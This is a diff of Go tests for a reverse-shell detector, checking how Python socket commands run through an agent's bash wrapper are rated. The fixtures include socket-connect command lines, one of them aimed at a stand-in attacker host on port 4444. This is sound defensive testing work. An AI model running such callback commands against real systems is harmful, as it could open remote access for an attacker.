@@ -675,12 +675,9 @@ func TestReverseShellPythonLoopbackLevels(t *testing.T) {
 			`python3 -c import socket, urllib.request; urllib.request.urlopen("http://localhost:3000/health")`), ThreatLevelHigh},
 		{"python -c without the socket API", snapshotWith(
 			`python -c import socket; socket.create_connection(("127.0.0.1",8000))`), ThreatLevelHigh},
-		// The wrapper an agent runs its commands through re-quotes the command:
-		// its own command line is flagged too, and it shows the same address.
-		{"agent shell wrapper", snapshotWith(`bash -c source /tmp/snap.sh 2>/dev/null || true && eval 'python3 -c "import socket; s=socket.socket(); print(s.connect_ex((` +
-			`'"'"'127.0.0.1'"'"'` + `,8000)))"' < /dev/null && pwd -P >| /tmp/cwd`), ThreatLevelHigh},
-		{"agent shell wrapper without the socket API", snapshotWith(`bash -c source /tmp/snap.sh 2>/dev/null || true && eval 'python3 -c "import socket; socket.create_connection((` +
-			`'"'"'127.0.0.1'"'"'` + `, 8000))"' < /dev/null && pwd -P >| /tmp/cwd`), ThreatLevelHigh},
+		// The wrapper an agent runs its commands through is a process of its own
+		// in the same poll; it is tested with its argv in
+		// TestReverseShellPythonLoopbackAgentWrapper, as the collector records it.
 		{"remote host:port next to a loopback literal", snapshotWith(
 			`python3 -c import socket; s=socket.socket(); s.connect(("127.0.0.1",8000)); print("see 10.0.0.9:4444")`), ThreatLevelCritical},
 		{"remote address", snapshotWith(remote), ThreatLevelCritical},
@@ -723,6 +720,68 @@ func TestReverseShellPythonLoopbackLevels(t *testing.T) {
 	}
 	if got := reverseShellThreats(off.Analyze(snapshotWith(loopback))); len(got) != 1 || got[0].Level != ThreatLevelHigh {
 		t.Errorf("off policy, socket indicator: got %+v, want one HIGH", got)
+	}
+}
+
+// The wrapper an agent runs its commands through is a process of its own in the
+// same poll, and the collector hands its argv over: `bash`, `-c`, and the
+// payload as one word. The wrapper has to read as loopback too, or pausing the
+// command inside it would not keep the container up. An agent's wrapper also
+// carries shell code before the command, and that code holds a quoted empty
+// string, which is no address.
+func TestReverseShellPythonLoopbackAgentWrapper(t *testing.T) {
+	const (
+		// The shell code the wrapper runs before the command, as its own command
+		// line reaches /proc: the quoted empty string is the shell's own test.
+		prefix = `source /tmp/snap.sh 2>/dev/null || true; case "$__cc_lib_rest" in ` +
+			`'"'"''"'"') break;; esac; eval `
+		suffix  = ` < /dev/null && pwd -P >| /tmp/cwd`
+		spliced = `'python3 -c "import socket; s=socket.socket(); print(s.connect_ex((` +
+			`'"'"'127.0.0.1'"'"'` + `,8000)))"'`
+		escaped = `'python3 -c "import socket; socket.create_connection((\"127.0.0.1\", 8000))"'`
+		remote  = `'python3 -c "import socket; s=socket.socket(); s.connect((` +
+			`'"'"'evil.example.com'"'"'` + `,4444))"'`
+		perl = `'perl -e "print socket.socket; connect(\"127.0.0.1\",8000)"'`
+	)
+	for _, tc := range []struct {
+		id      string
+		payload string
+		want    ThreatLevel
+	}{
+		{"spliced quotes", prefix + spliced + suffix, ThreatLevelHigh},
+		{"escaped quotes", prefix + escaped + suffix, ThreatLevelHigh},
+		{"without the shell code before it", `source /tmp/snap.sh 2>/dev/null || true && eval ` +
+			spliced + suffix, ThreatLevelHigh},
+		{"remote address", prefix + remote + suffix, ThreatLevelCritical},
+		// A quoted payload for another interpreter is not inline Python code, so
+		// a loopback address in it keeps CRITICAL.
+		{"another interpreter's payload", prefix + perl + suffix, ThreatLevelCritical},
+		// A payload the command line hands over as one quoted word is read as
+		// inline code only when it runs Python: a quoted `perl -e` that names the
+		// Python socket API is not the Python false alarm.
+		{"a quoted python payload", `'python3 -c "import socket; s=socket.socket(); ` +
+			`s.connect((\"127.0.0.1\",8000))"'`, ThreatLevelHigh},
+		{"a quoted payload for another interpreter", `'perl -e "print socket.socket; ` +
+			`connect(\"127.0.0.1\",8000)"'`, ThreatLevelCritical},
+		// The payload the end-to-end test runs in a container, whole.
+		{
+			"the wrapper the e2e test runs",
+			`source /tmp/snap.sh 2>/dev/null || true; case "$__cc_lib_rest" in ` +
+				`'"'"''"'"') break;; esac; eval 'python3 -c "import socket, time; ` +
+				`socket.create_connection((` + `'"'"'127.0.0.1'"'"'` +
+				`, 8000)); time.sleep(12)"' < /dev/null && pwd -P >| /tmp/cwd; sleep 12`,
+			ThreatLevelHigh,
+		},
+	} {
+		snap := snapshotWithProcess(argvProcess("bash", "bash", "-c", tc.payload))
+		got := reverseShellThreats(NewDetector(0, 0).Analyze(snap))
+		if len(got) != 1 {
+			t.Errorf("%s: got %d reverse-shell events, want 1 (%q)", tc.id, len(got), tc.payload)
+			continue
+		}
+		if got[0].Level != tc.want {
+			t.Errorf("%s: level = %s, want %s", tc.id, got[0].Level, tc.want)
+		}
 	}
 }
 
